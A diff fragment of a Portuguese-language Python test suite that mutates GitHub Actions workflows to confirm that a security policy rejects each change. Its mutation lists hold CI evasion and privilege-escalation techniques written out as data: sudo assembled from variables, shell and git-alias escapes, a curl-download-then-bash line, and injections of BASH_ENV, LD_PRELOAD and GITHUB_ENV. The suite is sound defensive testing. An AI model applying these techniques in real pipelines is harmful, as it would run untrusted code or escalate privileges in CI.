+        return lambda w: next(x for x in w["ci.yml"]["jobs"][job]["steps"] if nome_parte in str(x.get("name") or x.get("run") or ""))
+
+    def linha_no(job, nome_parte, linha):
+        def fn(w):
+            x = passo(job, nome_parte)(w)
+            x["run"] = run_de(x) + "\n" + linha + "\n"
+        return fn
+
+    def em_todos(fn):
+        def f(w):
+            for nj in CI_JOBS:
+                fn(w["ci.yml"]["jobs"][nj])
+        return f
+    pg = ("pg17", "PostgreSQL 17.11")
+    a2801 = {
+        "defaults.run.shell com sudo no workflow": lambda w: w["ci.yml"].update(defaults={"run": {"shell": "/usr/bin/sudo -n /usr/bin/bash -e {0}"}}),
+        "defaults.run.shell com sudo no job": lambda w: w["ci.yml"]["jobs"]["pg17"].update(defaults={"run": {"shell": "/usr/bin/sudo -n /usr/bin/bash -e {0}"}}),
+        "defaults.run (working-directory) no job": lambda w: w["ci.yml"]["jobs"]["tipos"].update(defaults={"run": {"working-directory": "src"}}),
+        "defaults no ops-rollback (outro workflow)": lambda w: w["ops-rollback.yml"].update(defaults={"run": {"shell": "/usr/bin/sudo -n /usr/bin/bash -e {0}"}}),
+        "container privilegiado": lambda w: w["ci.yml"]["jobs"]["pg17"].update(container={"image": "ubuntu", "options": "--privileged"}),
+        "services": lambda w: w["ci.yml"]["jobs"]["isolado"].update(services={"db": {"image": "postgres", "options": "--privileged"}}),
+        "shell do passo com sudo": lambda w: passo(*pg)(w).update(shell="/usr/bin/sudo -n /usr/bin/bash -e {0}"),
+        "sudo montado por variáveis no ci.yml": linha_no(*pg, "X=s; Y=udo; $X$Y -n id"),
+        "sudo montado por variáveis no ops-rollback": lambda w: w["ops-rollback.yml"]["jobs"]["reverter"]["steps"][-1].update(
+            run=run_de(w["ops-rollback.yml"]["jobs"]["reverter"]["steps"][-1]) + "\nX=s; Y=udo; $X$Y -n id\n"),
+        "passo novo no ops-autofix": lambda w: w["ops-autofix.yml"]["jobs"]["validar"]["steps"].insert(1, {"run": "echo oi"}),
+        "node -e": linha_no(*pg, "node -e 'require(\"child_process\").execSync(\"s\"+\"udo -n id\")'"),
+        "$PY -c novo": linha_no(*pg, "$PY -c 'import os; os.system(\"s\"+\"udo -n id\")'"),
+        "bash -c": linha_no(*pg, "bash -c 'id'"), "sh -c": linha_no(*pg, "sh -c id"), "dash -c": linha_no(*pg, "dash -c id"),
+        "printf para arquivo e bash do arquivo": linha_no(*pg, "printf '%s%s -n id' s udo > /tmp/f; bash /tmp/f"),
+        "command -p com comando montado": linha_no(*pg, "command -p $(printf %s s u d o) -n id"),
+        "alias do git": linha_no(*pg, "git -c alias.x='!id' x"),
+        "git config alias": linha_no(*pg, "git config alias.y '!id'; git y"),
+        "curl e bash de arquivo baixado": linha_no(*pg, "/usr/bin/curl -fsSL https://exemplo.invalid/y -o /tmp/y && bash /tmp/y"),
+        "pipeline para bash": linha_no(*pg, "echo id | bash"),
+        "wrapper timeout": linha_no(*pg, "timeout 5 bash /tmp/y"),
+        "wrapper env": linha_no(*pg, "env bash /tmp/y"),
+        "xargs": linha_no(*pg, "echo id | xargs sh"),
+        "arquivo da branch por caminho relativo": linha_no(*pg, "./scripts/preparar.sh"),
+        "arquivo criado na execução por caminho absoluto": linha_no(*pg, "/tmp/preparar"),
+        "comando fora da lista (perl)": linha_no(*pg, "perl -e 'system(\"id\")'"),
+        "comando fora da lista (make)": linha_no(*pg, "make preparar"),
+        "execução aprovada com argumento a mais": linha_no(*pg, 'bash .github/ops/pg17/rodar.sh "$PGI/node_modules" "$PGI/node" --extra'),
+        "execução aprovada movida para outro job": linha_no("tipos", "npm run lint", "npm run typecheck && node .github/ops/pg17/ligar.mjs x"),
+        "gravação em GITHUB_ENV": linha_no(*pg, 'echo "BASH_ENV=/tmp/x" >> "$GITHUB_ENV"'),
+        "gravação em GITHUB_PATH": linha_no(*pg, 'echo "/tmp" >> "$GITHUB_PATH"'),
+    }
+    for nome, fn in a2801.items():
+        w = com(fn)
+        check(f"A28-01 mutação reprova: {nome}", bool(problemas(w)))
+
+    def origem_sempre_pessoa(j):
+        o = j["steps"][1]
+        o["run"] = o["run"].replace('ORIGEM=pessoa; case "$REF" in autofix/*|revert/*) ORIGEM=agente ;; esac', "ORIGEM=pessoa")
+    a2802 = {
+        "origem sempre pessoa (em todos os jobs)": em_todos(origem_sempre_pessoa),
+        "checkout com outro ref": em_todos(lambda j: j["steps"][0]["with"].update(ref="${{ github.event.pull_request.head.sha }}")),
+        "checkout de outro repositório": em_todos(lambda j: j["steps"][0]["with"].update(repository="outra/conta")),
+        "checkout com credencial salva": em_todos(lambda j: j["steps"][0]["with"].update({"persist-credentials": True})),
+        "SHA do portão vindo do head do PR": em_todos(lambda j: j["steps"][2]["env"].update(SHA="${{ github.event.pull_request.head.sha }}")),
+        "SHA do portão lido de arquivo da branch": em_todos(lambda j: j["steps"][2].update(run=j["steps"][2]["run"].replace("set -euo pipefail\n", "set -euo pipefail\nSHA=$(cat .sha)\n", 1))),
+        "SHA da origem = HEAD (o commit testado)": em_todos(lambda j: j["steps"][1].update(run=j["steps"][1]["run"].replace("pull_request) SHA=$(git rev-parse HEAD^1) ;;", "pull_request) SHA=$(git rev-parse HEAD) ;;"))),
+        "portão diferente do aprovado (sem conferir links)": em_todos(lambda j: j["steps"][2].update(run=j["steps"][2]["run"].replace("-type l -print -quit", "-type x -print -quit"))),
+        "BASH_ENV no workflow": lambda w: w["ci.yml"]["env"].update(BASH_ENV=".github/ops/x.sh"),
+        "GIT_CONFIG_GLOBAL no job": lambda w: w["ci.yml"]["jobs"]["tipos"].update(env={"GIT_CONFIG_GLOBAL": ".github/ops/gitconfig"}),
+        "GIT_EXEC_PATH num passo": lambda w: w["ci.yml"]["jobs"]["tipos"]["steps"][1].update(env={"GIT_EXEC_PATH": "tests/seguranca"}),
+        "NODE_OPTIONS num passo": lambda w: passo("tipos", "npm run lint")(w) if False else w["ci.yml"]["jobs"]["tipos"]["steps"][-1].update(env={"NODE_OPTIONS": "--require ./x.js"}),
+        "LD_PRELOAD no workflow": lambda w: w["ci.yml"]["env"].update(LD_PRELOAD="/tmp/x.so"),
+        "BASH_ENV num workflow ops": lambda w: w["ops-publicar.yml"]["env"].update(BASH_ENV="/tmp/x"),
+        "variável comum nova no env do passo do portão": em_todos(lambda j: j["steps"][2]["env"].update(EXTRA="1")),
+        "variável nova no env do workflow": lambda w: w["ci.yml"]["env"].update(EXTRA="1"),
+        "runs-on self-hosted": lambda w: w["ci.yml"]["jobs"]["isolado"].update({"runs-on": "self-hosted"}),
+        "estrutura nova no job (strategy)": lambda w: w["ci.yml"]["jobs"]["tipos"].update(strategy={"matrix": {"x": [1]}}),
+        "chave nova no topo (concurrency)": lambda w: w["ci.yml"].update(concurrency={"group": "x"}),
+    }
+    for nome, fn in a2802.items():
+        w = com(fn)
+        check(f"A28-02 mutação reprova: {nome}", bool(problemas(w)))
+    # de ponta a ponta: a suíte inteira, com o workflow adulterado no próprio arquivo, reprova
+    import shutil
+    import tempfile
+    ponta = {
+        "defaults.run.shell com sudo no workflow (arquivo ci.yml)": ("ci.yml", "A28-02: estrutura", lambda t: t.replace("\njobs:\n", "\ndefaults:\n  run:\n    shell: /usr/bin/sudo -n /usr/bin/bash -e {0}\njobs:\n", 1)),
+        "origem sempre pessoa (arquivo ci.yml)": ("ci.yml", "A27-03", lambda t: t.replace('ORIGEM=pessoa; case "$REF" in autofix/*|revert/*) ORIGEM=agente ;; esac', "ORIGEM=pessoa")),
+        "BASH_ENV no env do workflow (arquivo ci.yml)": ("ci.yml", "A28-02: estrutura", lambda t: t.replace("\n  PY: /usr/bin/python3 -I -B -X pycache_prefix=/dev/null/sem-bytecode\n", "\n  PY: /usr/bin/python3 -I -B -X pycache_prefix=/dev/null/sem-bytecode\n  BASH_ENV: .github/ops/x.sh\n", 1)),
+        "sudo montado por variáveis (arquivo ops-rollback.yml)": ("ops-rollback.yml", "A28-01/A28-02: os cinco workflows", lambda t: t.replace("        run: |\n", "        run: |\n          X=s; Y=udo; $X$Y -n id\n", 1)),
+    }
+    for nome, (arq, marca, fn) in ponta.items():
+        d = tempfile.mkdtemp(prefix="politica-wf29-")
+        try:
+            shutil.copytree(os.path.join(ROOT, ".github"), os.path.join(d, ".github"))
+            shutil.copytree(os.path.join(ROOT, "tests", "seguranca"), os.path.join(d, "tests", "seguranca"))
+            shutil.copy(os.path.abspath(__file__), os.path.join(d, "tests", "seguranca", "workflow_policy_test.py"))
+            os.makedirs(os.path.join(d, "src", "components", "ui"))
+            shutil.copy(os.path.join(ROOT, "src", "components", "ui", "time-ago.tsx"), os.path.join(d, "src", "components", "ui", "time-ago.tsx"))
+            c = os.path.join(d, ".github", "workflows", arq)
+            t = open(c, encoding="utf-8").read()
+            t2 = fn(t)
+            open(c, "w", encoding="utf-8").write(t2)
+            r = subprocess.run([sys.executable, os.path.join(d, "tests", "seguranca", "workflow_policy_test.py")], capture_output=True, text=True,
+                               env={**os.environ, "NEXO_RAIZ_POLITICA": d, "NEXO_SEM_AUTOTESTE_POLITICA": "1"}, timeout=300)
+            check(f"de ponta a ponta (29ª): {nome} → a suíte inteira reprova na verificação {marca}",
+                  t2 != t and r.returncode != 0 and f"✗ {marca}" in r.stdout, r.stdout[-300:])
+        finally:
+            shutil.rmtree(d, ignore_errors=True)
+
+
 def autoteste_sem_comentarios():
     """N9: um comentário com o texto esperado não satisfaz nenhuma verificação (funções e uma cópia adulterada do ci.yml)."""
     print("# Guardiões ignoram comentários (auditoria 8, N9)")
@@ -1209,4 +1605,8 @@ def test_politica_dos_workflows():
 
 
 if __name__ == "__main__":
+    if sys.argv[1:] == ["--manifesto"]:
+        # gera o manifesto dos workflows atuais (para revisar e gravar em tests/seguranca/workflows-aprovados.json)
+        print(json.dumps(manifesto_de({f: load(f) for f in sorted(os.listdir(WF)) if f.endswith((".yml", ".yaml"))}), ensure_ascii=False, indent=1))
+        sys.exit(0)
     sys.exit(1 if run_all() else 0)
